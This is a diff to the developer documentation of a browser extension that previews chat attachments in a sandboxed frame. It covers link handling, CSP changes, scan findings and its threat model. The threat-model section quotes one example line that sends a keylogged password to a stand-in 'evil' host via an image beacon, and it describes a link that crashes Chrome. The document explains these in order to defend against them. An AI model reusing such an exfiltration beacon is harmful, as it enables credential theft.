@@ -31,7 +31,7 @@ Tests run on Node's built-in runner against `.ts` sources directly via Node 24 t
 
 Run one file with `node --test src/content/detector.test.ts`. Anything needing a DOM cannot be tested this way, which is why the diagram renderers are injected callbacks rather than imports.
 
-The eleven suites and what each is guarding:
+The twelve suites and what each is guarding:
 
 | File | Guards |
 | --- | --- |
@@ -45,6 +45,7 @@ The eleven suites and what each is guarding:
 | [src/sandbox/highlight.test.ts](src/sandbox/highlight.test.ts) | That hljs escapes as it tokenises — its output is inserted *unescaped* |
 | [src/sandbox/html-scan.test.ts](src/sandbox/html-scan.test.ts) | What counts as disguised code, including that real minified libraries do not; when wording makes a sign-in page |
 | [src/content/scan-banner.test.ts](src/content/scan-banner.test.ts) | The worst finding sets the level, no wording vouches for a file, an unknown code is dropped |
+| [src/sandbox/srcdoc-base.test.ts](src/sandbox/srcdoc-base.test.ts) | That every link left in a preview either resolves against `about:srcdoc` or has lost its `href`; the base staying after the doctype |
 | [src/shared/settings.test.ts](src/shared/settings.test.ts) | `normalise()` rejecting bad stored values, including non-https diagram servers |
 
 Load the extension by pointing `chrome://extensions` → "Load unpacked" at `dist/`. After a rebuild, click the reload icon on the extension card, then hard-reload the Google Chat tab — `npm run dev` rebuilds files but cannot reload the extension itself.
@@ -97,7 +98,7 @@ Shared message contracts live in [src/shared/protocol.ts](src/shared/protocol.ts
 
 `AttachmentKind` (`html` | `markdown` | `json` | `mermaid` | `plantuml`) is a **security boundary, not a display preference**. All five end at the same `srcdoc` sink that renders real HTML, so what separates them is who authored the document:
 
-- `html` — the file *is* the document, passed through untouched. **The only kind that can ever get `allow-scripts`.**
+- `html` — the file *is* the document, passed through untouched apart from the link handling in [Links inside a preview](#links-inside-a-preview). **The only kind that can ever get `allow-scripts`.**
 - `markdown` — [src/sandbox/document.ts](src/sandbox/document.ts) generates the document; [src/sandbox/markdown.ts](src/sandbox/markdown.ts) renders the source with raw HTML escaped and dangerous link schemes stripped.
 - `json` — the document is generated too, by [src/sandbox/json.ts](src/sandbox/json.ts); every key and value is escaped.
 - `mermaid`, `plantuml` — a whole `.mmd` or `.puml` file as one diagram. The document is generated, and the source is escaped on every path that shows it: drawing disabled, render failed, or fetch failed.
@@ -195,6 +196,21 @@ Known gaps, all deliberate: relative URLs (a `srcdoc` document has no base to re
 
 A blocked host is reported to the modal's warning bar via `ASSET_REPORT`, never written into the document. Without it a file whose CDN is not on the list renders unstyled and looks simply broken, with nothing naming the host to add.
 
+## Links inside a preview
+
+[src/sandbox/srcdoc-base.ts](src/sandbox/srcdoc-base.ts) runs on every document just before it becomes the frame's `srcdoc`, all five kinds. It exists because of two browser behaviours, both measured in Chrome 159 on 2026-12-28.
+
+**A `#id` link went to a white page.** A `srcdoc` document resolves URLs against its *parent's* URL, `chrome-extension://…/sandbox.html`, so `href="#b"` meant `sandbox.html#b`: a different document, and the frame navigated to the empty sandbox shell. Prototypes and wireframes that switch screens on `hashchange` were unusable. A `<base href="about:srcdoc">` goes in after the doctype, which makes the same link a same-document jump. The sandbox CSP's `base-uri 'none'` silently dropped that tag, so it is now `base-uri about:` — tested against `'self'`, `*` and `about:srcdoc`, it is the only value that admits it.
+
+**An unparseable link crashes the whole browser.** Clicking a link whose URL does not parse, inside a frame inside an extension's sandbox page, takes Chrome down with a failed `CHECK` about twenty seconds later — with a real mouse click, scripts on or off. The same click in an ordinary tab does nothing. `http://[x` always did this; with the base, every relative path (`other.html`, `../x`, even `href=""`) would have too. So:
+
+- In the markup, an `<a>`/`<area>` whose `href` (or SVG `xlink:href`) does not parse against `about:srcdoc` has the attribute renamed to `data-unresolved-href`. String surgery, as in `inline-assets.ts`: comments, `<script>`, `<style>`, `<textarea>` and `<title>` are consumed whole, attributes are read one at a time so `href=` inside another value is not mistaken for one, and nothing else changes.
+- With scripts on, a guard script goes in right after the base. It is the first script in the document, listens for `click` in the capture phase on `window`, and cancels a click on a link that does not parse — which is how a link built at runtime is covered.
+
+Do not remove either half on the strength of the other. Without the base, `#` links break again; without the disarming, the base turns a link to another file from a white frame into a browser crash. A test can catch neither: `npm test` passed through both. Checked live by clicking through the real sandbox page — static and script-built relative links with scripts off and on, `#b` with both, and a script-built screen switcher.
+
+A link to another file still goes nowhere, because that file was never sent. A deliberately hostile file can still hang its own frame, which is the existing resource-exhaustion residual risk, not new.
+
 ## The warning bar reports what is in the file
 
 An HTML file gets a bar only if [src/sandbox/html-scan.ts](src/sandbox/html-scan.ts) finds something, and [src/content/scan-banner.ts](src/content/scan-banner.ts) words it. Markdown, JSON and Mermaid get none, because this extension generates those documents. PlantUML says only where the source went.
@@ -209,6 +225,7 @@ Things not to undo:
 - **Findings are codes.** Nothing from the file can reach the bar on the host page.
 - **A bare `eval`, `atob` or `fromCharCode` is not obfuscation.** Measured 2026-11-07 on 14 CDN libraries: 7 contain `fromCharCode` and 2 `atob(`, including jQuery, React and Three.js, and none trips the shape-based rules. Decoding and then running the result is what counts.
 - **A login heading alone is not a sign-in page**, since documents about login flows are common. It takes a field to type into, or a button with that wording.
+- **`script-built` names the fix for a page that looks empty.** A wireframe whose screens are all drawn by a script showed only a title with scripts off and was reported as a broken preview. It fires on more than 500 characters of script, under 200 of visible text without scripts, and no image, SVG, video or embed. While scripts are off it replaces the plain script line and says to click *Enable scripts*; once they are on the plain line returns. It is never raised alongside `obfuscated`, and the banner drops it if both arrive — a disguised script must not get the line that nudges it on.
 - **`remote` exists because the old bar was removed.** It used to explain that the preview is cut off from the internet. Without it, a file with a remote image just looks broken.
 
 `allowScriptsByDefault` still applies before the scan is known, so a disguised file opens with its scripts running and the red bar says so. Holding them back would need a new "explicit click" field on the render message, and that setting is one the user chose.
@@ -332,7 +349,7 @@ Previewed files come from arbitrary coworkers and are treated as hostile. The th
 
 **Phishing and exfiltration — mitigated by two rules that must hold together.**
 
-1. **No network egress.** The sandbox CSP is `default-src 'none'` with narrow allowances: `img-src`/`media-src` are `data: blob:` only, `font-src data:`, `style-src 'unsafe-inline'` with no host, `script-src` with no host, `connect-src 'none'`, `form-action 'none'`, `frame-src 'self' data: blob:`. The sandbox flag list is `allow-scripts` alone — no `allow-popups`, `allow-modals`, `allow-forms`, or top navigation. Together these close fetch/XHR/WebSocket/beacon, image beacons, remote CSS and fonts, form POSTs, `window.open`, and frame or self navigation to a remote URL.
+1. **No network egress.** The sandbox CSP is `default-src 'none'` with narrow allowances: `img-src`/`media-src` are `data: blob:` only, `font-src data:`, `style-src 'unsafe-inline'` with no host, `script-src` with no host, `connect-src 'none'`, `form-action 'none'`, `frame-src 'self' data: blob:`, `base-uri about:`. The sandbox flag list is `allow-scripts` alone — no `allow-popups`, `allow-modals`, `allow-forms`, or top navigation. Together these close fetch/XHR/WebSocket/beacon, image beacons, remote CSS and fonts, form POSTs, `window.open`, and frame or self navigation to a remote URL.
 2. **Scripts are off by default.** The attachment frame is built with `sandbox=""` — every restriction on — and only gets `allow-scripts` when the user clicks *Enable scripts* on that preview, or turns on `allowScriptsByDefault`. A static render cannot capture keystrokes, which is what makes a fake login form in an attachment useless. For `markdown` and `json` the toggle does not exist at all, and `sandbox.ts` re-checks the kind rather than trusting the message.
 
 Rule 1 was the fix for a real hole: with `img-src *`, an attachment could keylog a fake Google login form and exfiltrate via `new Image().src = 'https://evil/?' + password`, since `form-action 'none'` blocks submission but not that.
@@ -340,6 +357,8 @@ Rule 1 was the fix for a real hole: with `img-src *`, an attachment could keylog
 PlantUML looks like it should be an exception to rule 1, and an earlier version made it one by allowlisting `https://www.plantuml.com` in `img-src`. It no longer is: the service worker fetches the diagram and the document displays a `data:` URI, so no host is reachable from previewed content. Resist re-adding a host to `img-src` — it would hand every previewed file a beacon channel to buy a feature that already works without one.
 
 Loading an HTML file's linked CSS, fonts, images and scripts is the same story a third time, and the one most likely to be "fixed" the wrong way. The tempting change is `style-src https://cdn…` — which reopens exactly the hole above, because a stylesheet can encode data into a selector's `url()` and the CSP no longer stops the request. What ships instead fetches through the worker and inlines the bytes, so the CSP is unchanged and previewed content still reaches no host. **It does move the threat model**, and precisely here: with `remoteAssets` on, hosts named in a file learn the recipient's IP and that the file was opened, at open time. That is static, author-known egress — it cannot carry anything the page observed. It is off by default, limited to an allowlist, and each host is a permission the user granted. Widening it to "any https origin" would collapse that distinction and should not be done quietly.
+
+`base-uri` was `'none'` until 1.4.2. `about:` admits only `about:` URLs as a base, so a file still cannot point its relative URLs at a host, and the only base that does anything is the extension's own `about:srcdoc`. Egress is unchanged; see [Links inside a preview](#links-inside-a-preview).
 
 The frame is rebuilt from scratch on each render in [src/sandbox/sandbox.ts](src/sandbox/sandbox.ts). The `sandbox` attribute is only read at load time, so mutating a live frame would silently keep the old permissions.
 
